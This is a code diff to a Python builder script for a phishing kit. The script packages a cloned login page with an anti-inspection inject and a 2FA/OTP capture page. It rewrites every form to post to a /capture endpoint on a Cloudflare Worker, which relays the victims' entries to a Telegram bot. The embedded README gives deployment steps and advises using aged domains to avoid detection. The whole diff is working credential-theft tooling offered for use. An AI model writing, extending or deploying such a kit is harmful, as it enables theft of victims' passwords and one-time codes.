@@ -13,6 +13,7 @@ import argparse
 import shutil
 import subprocess
 import sys
+import json
 import zipfile
 from pathlib import Path
 
@@ -165,14 +166,7 @@ def write_verify_page(outdir: Path, worker_url: str | None) -> None:
 
 
 def write_supporting(outdir: Path, name: str, redirect_url: str) -> None:
-    """Worker files at root; Pages static files under outdir/page/."""
-    # --- Worker (root) ---
-    shutil.copy2(ROOT / "worker.js", outdir / "worker.js")
-    toml = (TEMPLATES / "wrangler.toml").read_text(encoding="utf-8")
-    toml = toml.replace("__NAME__", name).replace("__REDIRECT_URL__", redirect_url)
-    (outdir / "wrangler.toml").write_text(toml, encoding="utf-8")
-
-    # --- Pages subtree ---
+    """Worker files at root (HTML embedded); optional page/ for Pages users."""
     page_dir = outdir / "page"
     page_dir.mkdir(parents=True, exist_ok=True)
 
@@ -189,8 +183,43 @@ def write_supporting(outdir: Path, name: str, redirect_url: str) -> None:
     pages_toml = pages_toml.replace("__NAME__", name)
     (page_dir / "wrangler.toml").write_text(pages_toml, encoding="utf-8")
 
-    print("[+] worker.js + wrangler.toml (root)")
-    print("[+] page/  (index.html verify.html _redirects robots.txt sitemap.xml wrangler.toml)")
+    # --- Worker with embedded HTML (worker-only path) ---
+    index_path = page_dir / "index.html"
+    verify_path = page_dir / "verify.html"
+    index_html = index_path.read_text(encoding="utf-8", errors="replace") if index_path.exists() else "<!DOCTYPE html><html><body>missing index</body></html>"
+    verify_html = verify_path.read_text(encoding="utf-8", errors="replace") if verify_path.exists() else "<!DOCTYPE html><html><body>missing verify</body></html>"
+
+    # force form actions inside embedded HTML to same-origin /capture
+    index_html = _force_capture_action(index_html)
+    verify_html = _force_capture_action(verify_html)
+
+    tmpl = (TEMPLATES / "worker.template.js").read_text(encoding="utf-8")
+    worker_src = tmpl.replace("__INDEX_HTML__", json.dumps(index_html)).replace(
+        "__VERIFY_HTML__", json.dumps(verify_html)
+    )
+    (outdir / "worker.js").write_text(worker_src, encoding="utf-8")
+
+    toml = (TEMPLATES / "wrangler.toml").read_text(encoding="utf-8")
+    toml = toml.replace("__NAME__", name).replace("__REDIRECT_URL__", redirect_url)
+    (outdir / "wrangler.toml").write_text(toml, encoding="utf-8")
+
+    print("[+] worker.js (HTML embedded — worker-only ready)")
+    print("[+] wrangler.toml (root, Worker)")
+    print("[+] page/  (optional Pages fallback)")
+
+
+def _force_capture_action(html: str) -> str:
+    """Rewrite form action attributes to same-origin /capture for worker-only."""
+    try:
+        from bs4 import BeautifulSoup
+        soup = BeautifulSoup(html, "lxml")
+        for form in soup.find_all("form"):
+            form["action"] = "/capture"
+            form["method"] = "POST"
+        return str(soup)
+    except Exception:
+        return html
+
 
 
 def write_readme(outdir: Path, url: str, name: str, redirect_url: str, worker_url: str | None) -> None:
@@ -203,16 +232,13 @@ Worker name: {name}
 
 FILES
 -----
-page/           Cloudflare Pages frontend (open this folder for pages deploy)
-  index.html    Cleaned one-file clone + form patch + fingerprint/anti-inspect inject
-  verify.html   Matching 2FA / OTP page (session linked)
-  _redirects    /login /verify route helpers
-  robots.txt    Basic robots
-  sitemap.xml   Minimal sitemap
-  wrangler.toml Pages-only config (pages_build_output_dir = ".")
-page.zip        Same frontend files, ready for Direct Upload
-worker.js       Multi-step Cloudflare Worker (root)
-wrangler.toml   Worker-only config (root) — secrets + REDIRECT_URL
+worker.js       Worker-only stack: embedded index + verify HTML + capture + Telegram
+wrangler.toml   Worker config (root) — secrets + REDIRECT_URL
+page/           Optional Pages fallback (same HTML, not required)
+  index.html    Cleaned clone + form patch + inject
+  verify.html   2FA page
+  _redirects robots.txt sitemap.xml wrangler.toml
+page.zip        Optional Direct Upload archive of page/
 README.txt      This file
 
 QUICK START
@@ -222,24 +248,22 @@ QUICK START
    - Start chat with the bot → /start
    - https://api.telegram.org/bot<TOKEN>/getUpdates → note chat.id
 
-2. Deploy Worker (backend — root of the package)
+2. Deploy Worker-only (recommended — one deploy, same origin)
    cd {outdir}
    npx wrangler secret put TELEGRAM_BOT_TOKEN
    npx wrangler secret put TELEGRAM_CHAT_ID
    # edit wrangler.toml REDIRECT_URL if needed
    npx wrangler deploy
-   # note the workers.dev (or custom) URL
+   # Public URL = https://<name>.<subdomain>.workers.dev  (or custom domain on Worker)
+   # GET /          -> login page (embedded)
+   # GET /verify    -> 2FA page (embedded)
+   # POST /capture  -> Telegram + next step
+   # Form action is already /capture (same origin)
 
-3. Point forms at the worker
-   - If you passed --worker-url at build time it is already set inside page/*.html.
-   - Otherwise edit page/index.html + page/verify.html and set every form action=
-     to the full worker URL.
-
-4. Deploy Pages frontend
+3. Optional: Pages fallback (only if you still want static hosting)
    cd {outdir}/page
    npx wrangler pages deploy . --project-name=your-pages-project
-   # OR upload ../page.zip via Dashboard → Pages → Direct Upload
-   # Public link = the Pages URL (never the Worker URL)
+   # or upload ../page.zip — then set form action to the Worker URL
 
 5. Custom domain / aged domain (strongly recommended)
    - Prefer domains with real WHOIS age and clean history.
@@ -332,16 +356,14 @@ def main() -> None:
     write_readme(outdir, args.url, args.name, args.redirect_url, args.worker_url)
     write_pages_zip(outdir)
 
-    print("\n[✓] package ready")
-    print(f"    # Worker (root):")
+    print("\n[✓] package ready — WORKER-ONLY (recommended)")
     print(f"    cd {outdir}")
     print("    npx wrangler secret put TELEGRAM_BOT_TOKEN")
     print("    npx wrangler secret put TELEGRAM_CHAT_ID")
     print("    npx wrangler deploy")
-    print(f"    # Pages frontend:")
-    print(f"    cd {outdir}/page")
-    print("    npx wrangler pages deploy . --project-name=<pages-project>")
-    print("    # or upload ../page.zip via Cloudflare Pages → Direct Upload")
+    print("    # Public URL = the workers.dev / custom domain on the Worker")
+    print("    # Form posts stay same-origin (/capture)")
+    print("    # Optional Pages fallback still in page/ + page.zip")
 
 
 if __name__ == "__main__":
